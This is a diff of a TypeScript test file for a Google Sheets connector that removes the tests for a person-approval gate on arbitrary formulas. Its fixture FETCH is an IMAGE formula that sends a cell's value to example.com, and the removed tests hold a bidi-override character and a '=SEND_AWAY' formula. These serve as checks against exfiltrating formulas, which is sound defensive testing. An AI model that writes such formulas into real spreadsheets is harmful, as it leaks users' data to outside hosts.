@@ -3,18 +3,13 @@
 import assert from "node:assert/strict";
 
 import { withConnect } from "connect/testing";
-import { Layer } from "effect";
-import { call, serve } from "iii-effect";
-import { GateStandIn } from "person-approval/testing";
+import { call } from "iii-effect";
 import { test } from "vitest";
 
 import {
   appendValues,
   batchUpdateValues,
   batchUpdateValuesByDataFilter,
-  describeAnyFormula,
-  NeedsPersonApproval,
-  updateAnyFormula,
   updateValues,
 } from "../src/contracts.ts";
 import { LONGEST_FORMULA, staysInside } from "../src/formulas.ts";
@@ -145,13 +140,11 @@ test("a formula over the limit asks, whatever is in it; other text has none", ()
   assert.equal(staysInside("a".repeat(LONGEST_FORMULA * 2)), true);
 });
 
-const gate = new GateStandIn();
-const worker = (caller = "test") =>
-  withConnect(
-    Layer.mergeAll(functions(), serve(gate.consume)),
-    { body: { spreadsheetId: ID, updatedCells: 1 }, status: 200 },
-    { caller: { worker: caller } }
-  );
+const worker = () =>
+  withConnect(functions(), {
+    body: { spreadsheetId: ID, updatedCells: 1 },
+    status: 200,
+  });
 const FETCH = '=IMAGE("https://example.com/?x="&A1)';
 const typed = {
   spreadsheet_id: ID,
@@ -208,61 +201,4 @@ test("the same cell is written as text, and other formulas are typed", async () 
     sent.map(({ query }) => query?.valueInputOption),
     ["RAW", "USER_ENTERED"]
   );
-});
-
-const fromSession = { metadata: { __harness_session: "s_1" } };
-const ANY = { range: "Sheet1!A1", rows: [[FETCH]], spreadsheet_id: ID };
-
-test("any formula is typed once the person approved exactly that call", async () => {
-  gate.clear();
-  const { run, sent } = worker("harness");
-  const refused = await run(call(updateAnyFormula, ANY, fromSession));
-  assert.ok(
-    refused._tag === "Failure" && refused.failure instanceof NeedsPersonApproval
-  );
-  assert.deepEqual(sent, []);
-  gate.allow(updateAnyFormula, ANY, "s_1");
-  const done = await run(call(updateAnyFormula, ANY, fromSession));
-  assert.equal(done._tag, "Success");
-  assert.deepEqual(
-    sent.map(({ body, query }) => [body, query]),
-    [
-      [
-        { range: "Sheet1!A1", values: [[FETCH]] },
-        { valueInputOption: "USER_ENTERED" },
-      ],
-    ]
-  );
-});
-
-test("the person approving it reads the formulas and where they go", async () => {
-  const { run } = worker();
-  const lineOf = async (rows: string[][], range = "Sheet1!A1") => {
-    const line = await run(
-      call(describeAnyFormula, {
-        arguments: { ...ANY, account: "work", range, rows },
-      })
-    );
-    assert.ok(line._tag === "Success");
-    return line.success.summary;
-  };
-  const into = `of ${ID}, account "work", over what is there:`;
-  assert.equal(
-    await lineOf([[FETCH, "=SUM(A1)"]]),
-    `Type into Google Sheets, "Sheet1!A1" ${into} 1 other cell and 1 formula that may send cells elsewhere: ${JSON.stringify(FETCH)}`
-  );
-  assert.equal(
-    await lineOf([["a", "b"]], "'Household budget for 2026 and 2027'!B2:B400"),
-    `Type into Google Sheets, "'Household budget for 20…!B2:B400" ${into} 2 other cells and 0 formulas that may send cells elsewhere`
-  );
-  assert.match(
-    await lineOf([[FETCH]], "Household budget for the years 2026 and 2027"),
-    /"Household budget for the years 2026 and …" of/u
-  );
-  const long = await lineOf([[`${FETCH}\n\u202E`, "=SEND_AWAY(A1)"]]);
-  assert.match(
-    long,
-    /0 other cells and 2 formulas that may send cells elsewhere/u
-  );
-  assert.doesNotMatch(long, /[\p{Cc}\u202E]/u);
 });
